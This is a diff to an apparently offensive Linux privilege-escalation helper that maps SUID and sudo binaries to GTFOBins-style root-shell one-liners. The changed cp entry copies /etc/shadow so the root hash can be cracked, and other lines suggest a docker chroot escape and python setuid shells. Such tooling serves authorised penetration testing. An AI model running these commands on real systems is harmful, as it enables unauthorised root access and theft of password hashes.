@@ -92,7 +92,9 @@ GTFO_SUID = {
     "python": "{p} -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'",
     "perl": "{p} -e 'exec \"/bin/sh\";'", "awk": "{p} 'BEGIN {{system(\"/bin/sh\")}}'",
     "less": "{p} /etc/profile  # puis !/bin/sh", "more": "{p} /etc/profile  # puis !/bin/sh",
-    "cp": "{p} /bin/sh /tmp/sh && chmod +s /tmp/sh && /tmp/sh -p",
+    # SUID cp s'exécute en root : la copie lit un fichier privilégié (chmod +s par l'utilisateur
+    # échouerait, la copie appartient à root). On récupère /etc/shadow pour casser le hash root.
+    "cp": "{p} /etc/shadow /tmp/.s 2>/dev/null && cat /tmp/.s   # hash root -> john/hashcat",
     "tar": "{p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
 }
 GTFO_SUDO = {
@@ -130,6 +132,10 @@ def _finding_command(f: dict) -> str:
         return f"ls -l {path}; file {path}; strings {path} | head -n 60"
     if kind == "group" and "docker" in title:
         return "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
+    # NOEXEC dans sudoers neutralise les échappements shell : ne pas proposer de commande fausse.
+    if kind == "sudo" and "NOEXEC" in f.get("why", ""):
+        return ("# sudoers impose NOEXEC : pas de shell via ce binaire. "
+                "Exploite sa fonction propre (lire/écrire un fichier privilégié).")
     if kind == "sudo" and re.search(r"(?i)\bALL\b", title):
         return "sudo su -   # accès sudo complet (ALL) : shell root direct"
     if kind in ("sudo", "suid"):
@@ -138,13 +144,14 @@ def _finding_command(f: dict) -> str:
         # argument (un script précis), sudoers restreint à CE script : pas de GTFOBins générique.
         bare = kind == "suid" or len(words_ev) == 1
         raw_bin, key = "", ""
-        for w in reversed(_BIN_IN_TITLE.findall(title)):
-            # Le titre ne garde que le nom du binaire, parfois versionné (python3.11, vim.basic,
-            # php8.2…) : on essaie le mot tel quel, puis sa forme normalisée (_gtfo_key).
-            k = w.lower() if w.lower() in table else (gtfo_key(w) if bare else "")
-            if k in table:
-                raw_bin, key = w, k
-                break
+        if bare:
+            for w in reversed(_BIN_IN_TITLE.findall(title)):
+                # Le titre ne garde que le nom du binaire, parfois versionné (python3.11,
+                # vim.basic, php8.2…) : mot tel quel, puis forme normalisée (_gtfo_key).
+                k = w.lower() if w.lower() in table else gtfo_key(w)
+                if k in table:
+                    raw_bin, key = w, k
+                    break
         if key:
             p = (f.get("evidence", "").strip().split()[0] if kind == "suid" and f.get("evidence", "").startswith("/")
                  else raw_bin)
